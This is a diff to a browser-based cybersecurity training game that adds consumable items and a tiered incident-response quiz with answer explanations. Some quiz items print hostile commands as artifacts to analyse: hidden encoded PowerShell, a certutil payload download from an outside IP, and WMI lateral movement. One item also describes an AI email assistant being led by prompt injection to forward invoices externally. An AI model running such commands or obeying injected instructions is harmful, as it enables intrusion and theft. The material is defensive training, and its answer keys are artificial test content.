@@ -107,6 +107,31 @@ button small{display:block;font-weight:400;font-size:12px;color:var(--dim)}
 .frow.past .node{opacity:.25}.frow.past .node.chosen{opacity:.9;border-color:var(--green)}
 .node.boss{border-color:var(--violet)}
 .legend{font-size:12px;color:var(--dim)}
+.tixtags{display:flex;gap:8px;flex-wrap:wrap;justify-content:center}
+.tixt{font:700 12px "JetBrains Mono",monospace;padding:3px 10px;border-radius:999px;background:#13263f;border:1px solid #23395a;color:#cbd5e1}
+.tixt.t1{color:#86efac;border-color:#166534}.tixt.t2{color:#fbbf24;border-color:#a16207}.tixt.t3{color:#fb7185;border-color:#9f1239}
+.tcode{margin:10px 0 0;padding:10px 12px;border-radius:10px;background:#050a12;border:1px solid #1e3354;color:#a7f3d0;font:13px/1.5 "JetBrains Mono",monospace;white-space:pre-wrap;overflow-wrap:anywhere;-webkit-user-select:text;user-select:text}
+.ordbtn{display:flex;align-items:center;gap:10px}
+.ordn{flex:none;width:24px;height:24px;border-radius:50%;display:grid;place-items:center;background:#0d1524;border:1px solid #2b4566;font:800 12px Inter,sans-serif}
+.ordbtn.picked{border-color:#38bdf8;opacity:.85}.ordbtn.picked .ordn{background:#0369a1;border-color:#7dd3fc}
+.pots{display:inline-flex;align-items:center;gap:4px;padding:2px 6px 2px 8px;border-radius:10px;background:#1f1708;border:1px solid #b45309}
+.pots .plbl{font:700 11px "JetBrains Mono",monospace;color:#fbbf24;margin-right:2px;white-space:nowrap}
+@media(max-width:1180px){.pots .plbl{font-size:10px}}
+.pots .plbl{cursor:help;text-transform:uppercase;letter-spacing:.04em}
+.pots.glow,.traypots.glow{animation:potglow 1.1s ease-in-out infinite alternate}
+@keyframes potglow{from{box-shadow:0 0 0 0 #fbbf2400}to{box-shadow:0 0 0 3px #fbbf2466,0 0 18px #fbbf24aa}}
+.traypots{margin-top:8px;padding:4px 5px 5px;border-radius:12px;background:#1f1708;border:1px solid #b45309}
+.traypots .lbl{color:#fbbf24;margin:0 0 3px;font-size:10px;font-weight:700}
+.tpr{display:flex;gap:4px;justify-content:center}
+.tpot{width:38px;height:38px;min-height:0;padding:0;font-size:20px;border-radius:10px;background:#2a1f0a;border-color:#b45309}
+.tpot:hover{border-color:#fbbf24}
+.tpot.coach{box-shadow:0 0 0 3px #34d399,0 0 18px #34d399aa;animation:coachp 1.1s ease-in-out infinite alternate}
+#potcall{position:fixed;z-index:44;width:min(320px,90vw);background:#1f1708f5;border:2px solid #fbbf24;border-radius:14px;padding:12px 14px;font-size:14px;line-height:1.45;color:#fef3c7;box-shadow:0 12px 32px #000c}
+#potcall.hidden{display:none}
+.potslot{width:28px;height:28px;display:grid;place-items:center;font-size:18px;border-radius:8px;cursor:pointer}
+.potslot:hover{background:#1e3354}.potslot.empty{border:1px dashed #2b4566;cursor:default;width:22px;height:22px;margin:3px}
+.potoffer{max-width:680px;padding:8px 14px;border-radius:12px;background:#0f2a24;border:1px solid #34d399;color:#d1fae5;font-size:14px}
+.potoffer button{min-height:34px;padding:4px 12px;margin-left:6px}
 .tmain.one{max-width:560px}
 .tmain.one .col{display:flex;flex-direction:column;gap:12px;width:100%}
 .tmain.one .col .board{max-width:none;width:100%;flex:none}
@@ -287,6 +312,7 @@ button.linkish{background:none;border:none;color:var(--blue);text-decoration:und
 <div id="toast" class="hidden"></div>
 <div id="ftip"></div>
 <div id="tut" class="hidden"></div>
+<div id="potcall" class="hidden"></div>
 <script>
 {
 // ---------- utilities ----------
@@ -397,7 +423,7 @@ const CARDS={
 };
 const STARTER=['block_ip','block_ip','block_ip','firewall','firewall','firewall','mfa','hotfix','isolate','awareness'];
 let POOL=Object.keys(CARDS).filter(k=>['common','uncommon','rare'].includes(CARDS[k].rarity));
-const cardCost=c=>{const d=CARDS[c.id];return c.up&&d.costU!=null?d.costU:d.cost;};
+const cardCost=c=>{const d=CARDS[c.id];if(c.free)return 0;return c.up&&d.costU!=null?d.costU:d.cost;};
 const playable=c=>{const d=CARDS[c.id];return !d.unplayable&&cardCost(c)<=C.energy&&!C.busy;};
 
 // ---------- threats ----------
@@ -609,21 +635,167 @@ function counterState(m){
   if(G.flags.ceoMfa&&act.every(t=>t==='identity')&&!C.permTags.has('identity'))return 'partial';
   return 'full';
 }
+// ---------- Scripts / Quick Fixes (one-use consumables, max 3) ----------
+const POT_MAX=3;
+const SCRIPTS={
+ nanites:{icon:'🦠',name:'Nanite Fabricator',h:['🧩','Make-It-Work Kit'],combat:true,rare:true,
+  desc:'Builds a free card that stops a threat\'s next move and puts it in your hand. It costs 0 this fight.',
+  hdesc:'Gives you a free card that stops a scammer\'s next move. It costs 0 this fight.',
+  use:()=>{let tag=null;for(const e of alive()){const m=e.intent;if(m&&m.counter&&counterState(m)==='none'){tag=m.counter[0];break;}}
+   const pool=TH().pool.concat(TH().starter).filter(k=>CARDS[k]&&!CARDS[k].unplayable&&CARDS[k].type!=='power'&&(!tag||(CARDS[k].tags||[]).includes(tag)));
+   const id=pick(pool.length?pool:TH().starter);C.hand.push({id,up:false,free:true});
+   return `🦠 The nanites built ${CARDS[id].name}${tag?` (${TAGS[tag][0]} ${TAGS[tag][1]})`:''}. It's free this fight.`;}},
+ copilot:{icon:'🤖',name:'AI Copilot',h:['📞','Phone a Friend'],combat:true,
+  desc:'This turn you count as every control type, so every "Stop with" attack is stopped.',
+  hdesc:'This turn a friend helps with everything: every "Stop with" trick is stopped.',
+  use:()=>{Object.keys(TAGS).forEach(t=>C.turnTags.add(t));return '🤖 Copilot engaged: every control is covered this turn.';}},
+ energy:{icon:'⚡',name:'Energy Drink',h:['☕','Strong Coffee'],combat:true,desc:'Gain 2 Compute this turn.',use:()=>{C.energy+=2;return '+2 Compute.';}},
+ logs:{icon:'📄',name:'Fresh Logs',h:['👀','Second Look'],combat:true,desc:'Draw 3 cards.',use:()=>{draw(3);return 'Drew 3 cards.';}},
+ shield:{icon:'🔥',name:'Firewall Burst',h:['🔕','Do Not Disturb'],combat:true,desc:'Gain 12 Hardening.',use:()=>{harden(12);return '+12 Hardening.';}},
+ takedown:{icon:'💥',name:'Emergency Takedown',h:['📣','Report to the FTC'],combat:true,desc:'Remediate 8 to ALL threats.',use:()=>{alive().forEach(e=>dmgTo(e,8));return 'Hit every threat for 8.';}},
+ contain:{icon:'⛓️',name:'Containment Script',h:['🔒','Freeze the Account'],combat:true,desc:'Knock every threat back a kill-chain stage and apply 2 Degraded to ALL.',
+  use:()=>{alive().forEach(e=>{if(e.stage>0)e.stage--;e.dt=0;e.degraded+=2;});return 'Threats contained and weakened.';}},
+ heal:{icon:'💊',name:'Restore Point',h:['🩹','First Aid Kit'],combat:false,desc:'Restore 15 Integrity and clear your Exposed and Degraded. Usable any time.',
+  use:()=>{G.hp=Math.min(G.maxHp,G.hp+15);if(C){C.player.exposed=0;C.player.degraded=0;}sfx('heal');return '+15 Integrity.';}}
+};
+const potName=k=>G&&G.theme==='home'?SCRIPTS[k].h[1]:SCRIPTS[k].name;
+const potIcon=k=>G&&G.theme==='home'?SCRIPTS[k].h[0]:SCRIPTS[k].icon;
+const potDesc=k=>G&&G.theme==='home'&&SCRIPTS[k].hdesc?SCRIPTS[k].hdesc:SCRIPTS[k].desc;
+const potWord=()=>G&&G.theme==='home'?'Quick Fix':'Script';
+function rollPot(){const ks=Object.keys(SCRIPTS);let k=pick(ks);if(SCRIPTS[k].rare&&rand()<.5)k=pick(ks);return k;}
+function addPot(k){if(!k||G.pots.length>=POT_MAX)return false;G.pots.push(k);G.potGlow=true;return true;}
+function potModal(i){
+  const k=G.pots[i];if(!k)return;const can=!SCRIPTS[k].combat||(G.screen==='combat'&&C&&!C.busy&&!C.over);
+  modal(`<div class="cx" style="max-width:460px;margin:20px auto 0;text-align:center"><div class="ci" style="font-size:48px">${potIcon(k)}</div><h2>${potName(k)}</h2><p style="font-size:15px">${potDesc(k)}</p>
+   ${can?'':'<p class="legend">Use this during a fight.</p>'}
+   <div class="row"><button class="primary" data-act="potUse" data-arg="${i}" ${can?'':'disabled'}>Use it</button><button data-act="potDrop" data-arg="${i}">Discard</button></div>
+   <p class="legend">${potWord()}s are one-use. You can hold ${POT_MAX}.</p></div>`);
+}
+const potSlots=()=>`<span class="pots ${G.potGlow?'glow':''}" title="${potWord()}s: one-use helpers. Tap one to use it."><span class="plbl" data-act="potHelp">${potWord()}s</span>${[0,1,2].map(i=>G.pots[i]?`<span class="potslot" data-act="pot" data-arg="${i}" title="${esc(potName(G.pots[i]))}">${potIcon(G.pots[i])}</span>`:'<span class="potslot empty"></span>').join('')}</span>`;
+function potOffer(o,label){
+  if(!o||!o.pot)return '';
+  if(o.potTaken)return `<div class="potoffer">✅ ${potIcon(o.pot)} <b>${potName(o.pot)}</b> added to your ${potWord()}s.</div>`;
+  const full=G.pots.length>=POT_MAX;
+  return `<div class="potoffer">${label} ${potIcon(o.pot)} <b>${potName(o.pot)}</b>: ${potDesc(o.pot)} <button data-act="potTake" ${full?'disabled':''}>${full?'Slots full':'Take it'}</button>${full?' <span class="legend">Use or discard one from the top bar first.</span>':''}</div>`;
+}
 // ---------- incident tickets (quiz events) ----------
 let EVENTS=[
- {t:'"Verify you are human"',q:'A user says a website showed a CAPTCHA telling them to press Win+R, paste a command and hit Enter. They did it. First move?',o:['Isolate the host and hunt for what the pasted command ran','Have them clear their browser cache','Nothing, CAPTCHAs are normal'],why:'This is ClickFix (ATT&CK T1204, User Execution). The page put a malicious command on the clipboard. Treat it as code execution: isolate, pull process and PowerShell logs, and look for follow-on payloads like infostealers.'},
- {t:'40 MFA prompts overnight',q:'A sales rep got 40 MFA push prompts overnight and finally approved one to make them stop.',o:['Revoke their sessions, reset the password, and move to number matching or FIDO2','Remind them not to approve prompts and close the ticket','Turn off MFA for them since it is annoying'],why:'MFA fatigue (ATT&CK T1621). The attacker already had the password, and the approval handed them a session. Kill sessions, reset credentials, and move to phishing-resistant MFA.'},
- {t:'The helpful email assistant',q:'Your AI email assistant summarized an inbound vendor email, then created an inbox rule forwarding invoices to an outside address.',o:['Treat it as prompt injection: pull the agent\'s tool access, remove the rule, review its recent actions','Retrain the model on more emails','Delete the vendor email and move on'],why:'Indirect prompt injection (MITRE ATLAS AML.T0051). Hidden text in the email gave the agent instructions. Agents need least-privilege tools and human approval for actions like forwarding rules.'},
- {t:'reqeusts',q:'A developer installed the Python package "reqeusts" (not "requests") on their laptop yesterday.',o:['Remove it, rotate every secret on that machine, and hunt for outbound connections','Uninstall it, problem solved','Block PyPI for the whole company forever'],why:'Typosquatting is a supply chain attack (ATT&CK T1195). Malicious packages often steal tokens at install time, so uninstalling is not enough. Assume the secrets are gone.'},
- {t:'.locked',q:'Files on a shared drive are being renamed to .locked and a README appeared in every folder.',o:['Isolate affected hosts, disable the account doing it, preserve evidence, start the IR plan','Pay the ransom right away to save time','Reboot every server to stop it'],why:'Ransomware (ATT&CK T1486). Contain first. Blind reboots can destroy memory evidence. Paying is a business and legal decision, never a first move.'},
- {t:'One password, many doors',q:'Logs show thousands of logins from rotating cloud IPs, each trying the same password across hundreds of accounts.',o:['Password spraying: enforce MFA, block legacy auth, alert on one-password-many-accounts patterns','Block each IP as it shows up','Lock every account in the company'],why:'Password spraying (ATT&CK T1110.003) stays under lockout thresholds. IP blocking is whack-a-mole. MFA and pattern-based detections win.'},
- {t:'Exploited in the wild',q:'A vendor confirms a critical VPN appliance bug is being exploited in the wild. A patch is out.',o:['Patch or mitigate now, then hunt for signs of exploitation before the patch','Wait for the next monthly maintenance window','Patch it and assume you are fine'],why:'Exploit Public-Facing Application (ATT&CK T1190). Known-exploited bugs on edge devices are top priority (see CISA KEV). Patching closes the door but does not evict anyone already inside.'},
- {t:'The all-access agent',q:'A team gave an internal AI agent an admin API key "so it never gets blocked." It can now reach every system.',o:['Replace it with scoped, short-lived credentials and log every tool call','Leave it, the agent is trusted','Share the same key with the other agents for consistency'],why:'Over-permissioned agents are a top AI security risk. Hijacked or buggy, an agent can do anything its credentials allow. Scope keys to the task, expire them, audit actions.'},
- {t:'MFA was on...',q:'A user\'s account was taken over even though MFA is enabled. Last week they ran a "free game cheat" download.',o:['Likely an infostealer took session cookies: revoke all sessions, reimage, reset passwords','MFA must be broken, disable it','Just reset the password'],why:'Infostealers (ATT&CK T1555, T1539) grab session cookies, which skip MFA. A password reset alone leaves the stolen session alive.'},
- {t:'My voice is my login',q:'Finance gets a call that sounds exactly like the CFO, demanding an urgent wire transfer before a "confidential acquisition" closes today.',o:['Hang up and verify by calling the CFO back on a known number before anything moves','Send it, the voice was clearly the CFO','Ask the caller a security question about the company'],why:'Voice deepfakes make vishing (ATT&CK T1566.004) very convincing. Verify money requests out of band using contact details you already have, and require a second approver.'},
- {t:'You didn\'t say the please word',q:'A developer quit angry last month. Today, deploys fail and a mocking animation loops on every admin console.',o:['Hunt for logic bombs and backdoors in their recent commits and scheduled jobs, and confirm all their access was revoked','Restart the consoles and hope it stops','Email the ex-developer and ask nicely'],why:'Insider sabotage often hides in scheduled tasks (ATT&CK T1053) or code changes. Offboarding has to revoke access on day one, and high-risk changes need peer review.'},
- {t:'Shall we play a tournament?',q:'An internet scanning site shows one of your building-control panels online, still using the vendor\'s default login.',o:['Pull it off the internet, change the default credentials, and check its logs for past logins','Leave it, nobody knows the address','Change the page title so it is harder to find'],why:'Default accounts (ATT&CK T1078.001) on exposed devices get found by automated scanners within hours. Put management interfaces behind a VPN, change defaults, and check whether someone got there first.'},
- {t:'"We hacked the Gibsun"',q:'A hacktivist group posts on social media that they breached your company. There is no proof, but reporters are calling.',o:['Investigate the claim against your logs and any samples, and loop in IR, legal and comms before saying anything','Deny everything publicly right away','Pay them to stay quiet'],why:'Many breach claims are exaggerated or recycled from old leaks, but some are real. Verify with evidence before you confirm or deny, and keep legal and communications in the loop.'}
+ // ---------- TIER 1: Perimeter fundamentals (plausible distractors) ----------
+ {tier:1,fmt:'mc',t:'"Verify you are human"',q:'A user says a website CAPTCHA told them to press Win+R, paste a command and hit Enter. They did. What is your first move?',
+  o:['Isolate the host, then pull PowerShell and process history to see what ran','Reset the user\'s password and tell them to avoid that website','Run a full antivirus scan and close the ticket if it comes back clean','Block the website\'s domain at the proxy and send an awareness reminder'],
+  why:'This is ClickFix (ATT&CK T1204). The user ran attacker code themselves, so treat it as execution: contain the host and find out what the command did. A clean AV scan proves little, since these payloads often run in memory or drop infostealers AV misses.'},
+ {tier:1,fmt:'mc',t:'40 MFA prompts overnight',q:'A sales rep got 40 MFA push prompts overnight and approved one to make them stop.',
+  o:['Revoke active sessions, reset the password, and enforce number matching','Reset the password and remind the user not to approve unexpected prompts','Temporarily disable MFA on the account to stop the prompt flood','Block the source IP of the sign-in attempts at the firewall'],
+  why:'MFA fatigue (ATT&CK T1621). The attacker already had the password, and the approval minted a session. A password reset alone leaves that session alive, so revoke sessions too, and move to number matching or phishing-resistant MFA.'},
+ {tier:1,fmt:'mc',t:'reqeusts',q:'A developer installed the Python package "reqeusts" (not "requests") on their laptop yesterday.',
+  o:['Remove it and rotate every credential and token reachable from that machine','Uninstall the package and run a dependency audit on the project','Add "reqeusts" to the package blocklist so it can\'t be installed again','Reimage the laptop and restore the developer\'s files from backup'],
+  why:'Typosquatting is a supply chain attack (ATT&CK T1195). Malicious packages usually steal tokens and keys at install time. Uninstalling or even reimaging does not un-steal them, so the secrets must be rotated.'},
+ {tier:1,fmt:'mc',t:'One password, many doors',q:'Logs show thousands of logins from rotating cloud IPs, each trying the same password across hundreds of accounts.',
+  o:['Enforce MFA, block legacy authentication, and alert on one-password-many-accounts','Lower the lockout threshold so accounts lock after two failed attempts','Block the source IP ranges at the firewall as they appear','Force an immediate password reset for every account in the company'],
+  why:'Password spraying (ATT&CK T1110.003) stays under lockout thresholds, and tighter lockouts mostly lock out real users. IPs rotate faster than you can block them. MFA, no legacy auth, and pattern-based detection actually stop it.'},
+ {tier:1,fmt:'mc',t:'My voice is my login',q:'Finance gets a call that sounds exactly like the CFO, demanding an urgent wire before a "confidential acquisition" closes today.',
+  o:['Hang up and call the CFO back on a number from the company directory','Ask the caller a personal question only the real CFO would know','Process it, but require the CFO to confirm by email first','Send it, but cap the transfer at the normal approval limit'],
+  why:'Voice deepfakes (ATT&CK T1566.004) defeat "I recognize the voice." Personal details are often public, and an email confirmation may be on an account the attacker controls. Verify out of band using contact details you already had.'},
+ {tier:1,fmt:'mc',t:'Search and destroy',q:'One user reports a phishing email. Mail logs show the same message landed in 300 inboxes an hour ago.',
+  o:['Purge it from every mailbox, then find out who clicked or replied','Thank the reporter and block the sender\'s address','Send a company-wide warning asking people to delete it','Block the sender\'s domain at the gateway and close the ticket'],
+  why:'Blocking stops future mail, not the 300 copies already delivered. Pull them all, then check click and reply logs, because anyone who entered credentials needs follow-up. Reporters are your fastest sensor.'},
+ {tier:1,fmt:'mc',t:'Found in the parking lot',q:'An employee found a USB drive labeled "Q4 Bonuses" in the parking lot and brought it to the help desk.',
+  o:['Hand it to security to analyze in an isolated sandbox','Plug it into an offline laptop to check who it belongs to','Plug it into a kiosk machine that has antivirus enabled','Wipe it on a workstation and add it to the spare drive pile'],
+  why:'Baited USB drops (ATT&CK T1091) work because curiosity is strong. "Offline" machines can still be infected and carried back in, and some devices pretend to be keyboards. Only analyze it in an environment built for it.'},
+ {tier:1,fmt:'mc',t:'Shall we play a tournament?',q:'An internet scanning site shows one of your building-control panels online, still using the vendor\'s default login.',
+  o:['Take it off the internet, change the defaults, and review its login history','Change the default password and leave it online for the vendor','Restrict it so only the vendor\'s IP address can reach it','Leave it until the vendor\'s next scheduled maintenance visit'],
+  why:'Default accounts (ATT&CK T1078.001) on exposed devices are found by scanners within hours. Changing the password closes the door going forward, but someone may already be in, so check the history. Management interfaces belong behind a VPN.'},
+ {tier:1,fmt:'mc',t:'Left on the train',q:'An employee reports their company laptop was stolen from their car an hour ago.',
+  o:['Confirm disk encryption, remotely lock or wipe it, and revoke its sessions and tokens','Reset the user\'s password and wait a day to see if it turns up','Report it to IT asset management so the inventory is updated','File a police report and order a replacement laptop'],
+  why:'Encryption protects the data at rest, but saved sessions and tokens can still work if the device wakes up online. Lock or wipe it, kill its sessions, and confirm encryption status for any breach assessment.'},
+ // ---------- TIER 2: DMZ analysis, triage and best first move ----------
+ {tier:2,fmt:'mc',kind:'artifact',t:'Read the process tree',q:'EDR flagged this process tree on an accountant\'s laptop. What is the most likely story?',
+  code:'WINWORD.EXE\n └─ powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA...',
+  o:['A malicious Office document launched hidden, encoded PowerShell','A Windows update script running with standard parameters','An admin task deployed through Office group policy','Normal macro behavior, since Office routinely encodes commands'],
+  why:'Word spawning PowerShell with -nop (no profile), -w hidden and -enc (base64 command) is a classic malicious document chain (ATT&CK T1204.002 then T1059.001). Office rarely has a legitimate reason to launch hidden PowerShell.'},
+ {tier:2,fmt:'mc',kind:'artifact',t:'Impossible, or stolen?',q:'Sign-in logs for one user. What best explains the second entry?',
+  code:'09:02  j.smith  Columbus, US  Success  MFA: completed (Authenticator)\n09:14  j.smith  Lagos, NG     Success  MFA: satisfied by claim in token',
+  o:['The session token was stolen and replayed, likely from adversary-in-the-middle phishing','The user is traveling and switched to a VPN exit node','MFA is misconfigured to skip prompts for foreign sign-ins','A geolocation database error mislabeled the user\'s IP address'],
+  why:'Twelve minutes, two continents, and no new MFA because the token already carried the MFA claim. That is token theft and replay (ATT&CK T1550, T1539), common after AiTM phishing kits. Revoke the user\'s sessions and find the phishing email.'},
+ {tier:2,fmt:'mc',kind:'artifact',t:'Living off the land',q:'This command ran on a file server at 2:41 AM. What is it?',
+  code:'certutil.exe -urlcache -split -f http://203.0.113.50/a.txt C:\\Users\\Public\\a.exe',
+  o:['A built-in tool abused to download a payload (Ingress Tool Transfer)','A certificate renewal against the internal certificate authority','A Windows Update cache cleanup job','A connectivity test run by the IT team'],
+  why:'Certutil is a signed Windows binary that attackers abuse to download files (ATT&CK T1105). Downloading a .txt and saving it as an .exe in a public folder at 2:41 AM is a strong malicious signal.'},
+ {tier:2,fmt:'mc',kind:'triage',t:'Four alerts, one analyst',q:'These four alerts arrive at the same time. Which do you work first?',
+  o:['A service account added a user to Domain Admins at 2:13 AM','Impossible travel sign-in for a summer intern','The email gateway blocked a phishing message','Antivirus quarantined a known adware file'],
+  why:'An unexpected Domain Admins change (ATT&CK T1098) can mean the attacker already owns the domain, the highest-impact item here. The blocked email and quarantined adware were already handled, and the intern alert matters but carries less privilege.'},
+ {tier:2,fmt:'mc',kind:'artifact',t:'Chatty DNS',q:'One workstation is making these DNS queries every 30 seconds, all TXT records, each with a different random subdomain.',
+  code:'a8f3k2q1.sync.cdn-metrics[.]top  TXT\n7bz0x9mm.sync.cdn-metrics[.]top  TXT\nqq41ptd8.sync.cdn-metrics[.]top  TXT',
+  o:['DNS tunneling, likely command-and-control or data exfiltration','A content delivery network performing load balancing','Normal DNSSEC validation traffic from the resolver','A misconfigured printer searching for driver updates'],
+  why:'High-entropy unique subdomains, TXT records and a fixed beacon interval to an odd domain point to DNS tunneling (ATT&CK T1071.004). The data is hidden in the subdomain labels and the replies.'},
+ {tier:2,fmt:'mc',kind:'artifact',t:'Read the headers',q:'An email "from the CEO" asks for gift cards. Which detail is the strongest indicator of spoofing?',
+  code:'From:        "Dana Ruiz, CEO" <dana.ruiz@example-retail.com>\nReturn-Path: <bounce@mailer-x.example.net>\nSPF:         fail\nDKIM:        none\nSent:        Sat 11:52 PM',
+  o:['SPF fails and the return path does not match the sender\'s domain','The message was sent late on a Saturday night','The email uses the CEO\'s real name and title','The message does not contain any attachment'],
+  why:'Authentication results are evidence. Odd timing and urgency are clues, but SPF failing with a mismatched return path means the message did not come from your domain\'s mail servers.'},
+ {tier:2,fmt:'mc',kind:'best',t:'Catch the roaster',q:'You suspect Kerberoasting. Which signal best catches it?',
+  o:['A burst of service ticket requests using RC4 encryption from one account','Many failed logons from a single source IP address','New services being installed on a domain controller','Large outbound transfers to a cloud storage provider'],
+  why:'Kerberoasting (ATT&CK T1558.003) requests service tickets, often RC4-encrypted because they are easier to crack offline (event 4769, encryption type 0x17). Failed logons, new services and exfiltration are other techniques.'},
+ {tier:2,fmt:'mc',kind:'best',t:'The helpful email assistant',q:'Your AI email assistant summarized a vendor email, then created an inbox rule forwarding invoices to an outside address. All of these help. What comes first?',
+  o:['Cut the agent\'s tool permissions, then remove the rule and review its recent actions','Delete the forwarding rule and notify the finance team','Block the outside address at the mail gateway','Report the vendor email as phishing to the security team'],
+  why:'Indirect prompt injection (MITRE ATLAS AML.T0051). The agent is the compromised component and may have taken other actions, so stop it from acting first. Removing one rule while the agent still has tools leaves the door open.'},
+ {tier:2,fmt:'mc',kind:'best',t:'Exploited in the wild',q:'A vendor confirms a critical VPN appliance bug is being exploited in the wild. A patch is out. What is the best plan?',
+  o:['Patch or mitigate now, then hunt for signs of exploitation before the patch','Patch in tonight\'s maintenance window and confirm the version','Add an IPS signature now and patch in the monthly cycle','Disable the VPN entirely until the next monthly patch cycle'],
+  why:'Known-exploited edge bugs (ATT&CK T1190, see CISA KEV) need action now, and patching does not evict anyone who got in before the fix. Hunting is the part people skip.'},
+ {tier:2,fmt:'mc',kind:'best',t:'MFA was on...',q:'An account was taken over even though MFA is enabled. The user ran a "free game cheat" last week. What is the right response?',
+  o:['Revoke all sessions and tokens, reimage the device, then reset credentials','Reset the password and require the user to re-register MFA','Reimage the device, since the stolen password is now useless','Disable the account permanently and issue a new one'],
+  why:'Infostealers (ATT&CK T1555, T1539) take session cookies that bypass MFA. Revoke sessions first, clean the device so it does not steal the new password, then reset. Order matters.'},
+ {tier:2,fmt:'mc',kind:'best',t:'You didn\'t say the please word',q:'A developer quit angrily last month. Today deploys fail and a mocking animation loops on admin consoles.',
+  o:['Hunt their recent commits and scheduled jobs for logic bombs, and verify all their access is gone','Roll back the last deployment and restart the admin consoles','Restore the consoles from last week\'s backup and monitor','Contact the former developer\'s lawyer about the damage'],
+  why:'Insider sabotage often hides in scheduled tasks (ATT&CK T1053) or code that triggers later. Rolling back one deploy misses other planted triggers. Verify offboarding actually revoked everything, including API keys.'},
+ {tier:2,fmt:'order',t:'Run the playbook',q:'Tap the incident response phases in the order you would run them.',
+  o:['Detect and analyze','Contain','Eradicate','Recover','Lessons learned'],
+  why:'This follows the NIST incident response lifecycle: confirm what is happening, stop the spread, remove the attacker, restore safely, then improve. Skipping containment to "clean up fast" is how reinfections happen.'},
+ // ---------- TIER 3: Internal Network judgment calls ----------
+ {tier:3,fmt:'mc',kind:'best',t:'Golden ticket',q:'You confirmed attackers forged Kerberos tickets (Golden Ticket). What does recovery require?',
+  o:['Reset the krbtgt password twice, waiting for replication between resets','Reset the krbtgt password once and reboot every domain controller','Reset all user passwords, since krbtgt is not involved','Disable Kerberos and fall back to NTLM until things settle'],
+  why:'Golden Tickets (ATT&CK T1558.001) are signed with the krbtgt key. The domain keeps the previous key too, so it must be reset twice, with a pause for replication so you do not break the domain.'},
+ {tier:3,fmt:'mc',kind:'artifact',t:'3 AM finance traffic',q:'This ran from a finance workstation at 3:07 AM. What is happening?',
+  code:'wmic /node:10.20.4.17 process call create "cmd /c rundll32 C:\\ProgramData\\x.dll,Start"',
+  o:['Lateral movement: remote execution on another host via WMI','Routine software inventory collection by the management agent','A user mapping a network drive to a shared folder','Windows Defender scanning a remote file share'],
+  why:'WMI process creation on a remote node (ATT&CK T1047) running rundll32 against a DLL in ProgramData is classic hands-on-keyboard lateral movement. Finance workstations should not be executing code on other hosts at 3 AM.'},
+ {tier:3,fmt:'mc',kind:'best',t:'Can you trust the backups?',q:'Attackers had domain admin for three weeks. Backups live on a domain-joined server using the same admin credentials. Ransomware just hit.',
+  o:['Assume backups may be tampered with, and validate them in isolation before restoring','Restore last night\'s backup, since it is the most recent clean copy','Restore the oldest available backup, since it predates the attack','Skip backups entirely and rebuild every system from scratch now'],
+  why:'With three weeks of admin access, attackers often corrupt, delete or plant persistence in backups. Last night\'s copy may contain the backdoor, and the oldest may predate it but still be tampered with. Test before trusting.'},
+ {tier:3,fmt:'mc',kind:'best',t:'The CEO wants it back',q:'Ransomware recovery is underway. The CEO wants every system back online in two hours. You have not found initial access yet.',
+  o:['Explain the reinfection risk and propose phased restoration of critical systems with extra monitoring','Bring everything back online as asked, since the business comes first','Refuse to restore anything until the investigation is fully complete','Restore everything but disable EDR temporarily to speed up recovery'],
+  why:'Restoring without knowing how they got in invites a second encryption. Refusing outright ignores real business harm. Good incident leaders translate risk into options the business can choose from.'},
+ {tier:3,fmt:'mc',kind:'best',t:'Signed and dangerous',q:'A trusted vendor\'s signed software update starts beaconing to an unknown domain on 40 servers.',
+  o:['Block the domain, isolate affected servers, contact the vendor, and hunt for follow-on activity','Trust it, since the update is digitally signed by the vendor','Uninstall the update everywhere and close the ticket','Wait for the vendor\'s public advisory before taking action'],
+  why:'Supply chain compromises (ATT&CK T1195.002) ship signed, so a signature proves origin, not safety. Uninstalling misses anything the implant already did. Contain, engage the vendor, and hunt.'},
+ {tier:3,fmt:'mc',kind:'best',t:'400 alerts a day',q:'Your new detection catches the attacker\'s tool, but it also fires 400 times a day on legitimate admin activity.',
+  o:['Tune it with context (parent process, host role, time) and route high-confidence hits to the SOC','Disable it, since 400 alerts a day is unmanageable for the team','Leave it as is, because missing the attacker would be worse','Only enable it on weekends when admins are not working'],
+  why:'Detection engineering means trading noise for signal with context, not turning rules off or burying analysts. Alert fatigue is how real attacks get missed.'},
+ {tier:3,fmt:'mc',kind:'best',t:'Data is gone',q:'You confirmed customer personal data was exfiltrated. What is the most important next step?',
+  o:['Engage legal and privacy now to assess notification duties and deadlines','Finish the full investigation before telling anyone outside security','Email every customer today before legal has reviewed anything','Post a public statement on social media to get ahead of the story'],
+  why:'Many breach notification laws start the clock when you confirm the breach, and some deadlines are short. Legal and privacy determine who must be notified, when and how. Saying something wrong in public creates new problems.'},
+ {tier:3,fmt:'mc',kind:'best',t:'"We hacked the Gibsun"',q:'Hacktivists post that they breached you, with no proof. Reporters are calling. What do you do?',
+  o:['Investigate the claim against your logs and any samples, and loop in IR, legal and comms before saying anything','Deny it publicly right away to protect the company\'s reputation','Confirm a "possible incident" publicly to look transparent','Ignore it, since unproven claims are usually false'],
+  why:'Many claims are exaggerated or recycled from old leaks, but some are real. A quick denial that turns out wrong is far worse than a careful "we are investigating."'},
+ {tier:3,fmt:'order',t:'The first hour of ransomware',q:'Ransomware is spreading. Tap these steps in the order you would do them.',
+  o:['Isolate affected hosts and network segments','Preserve memory and logs from an infected host','Identify initial access and attacker persistence','Reset compromised accounts, including krbtgt','Restore from validated clean backups'],
+  why:'Stop the spread, capture evidence before it vanishes, learn how they got in and what they left behind, evict them by killing their credentials, then restore. Restoring before eviction just hands them fresh systems.'},
+ // ---------- CLOUD (Act 2) ----------
+ {tier:'c',fmt:'mc',kind:'best',t:'"Office Viewer" wants your mail',q:'Hundreds of users granted Mail.Read to an app named "Office Viewer" from an unverified publisher.',
+  o:['Revoke the app\'s consent grants and tokens tenant-wide, then restrict user consent','Reset every affected user\'s password and require MFA re-registration','Block the app\'s website at the web proxy','Ask users to remove the app from their account settings'],
+  why:'Consent phishing (ATT&CK T1528) gives the app its own tokens. Password resets do not revoke OAuth grants. Revoke the grants centrally and stop users from consenting to unverified apps.'},
+ {tier:'c',fmt:'mc',kind:'best',t:'Two weeks public',q:'A storage bucket with customer exports was public for two weeks. Access logs show downloads from unknown IPs.',
+  o:['Make it private, then use access logs to determine exactly what was downloaded','Make it private and close the ticket, since the exposure is fixed','Delete the bucket so the data cannot be accessed again','Rotate the bucket\'s encryption key and keep it as is'],
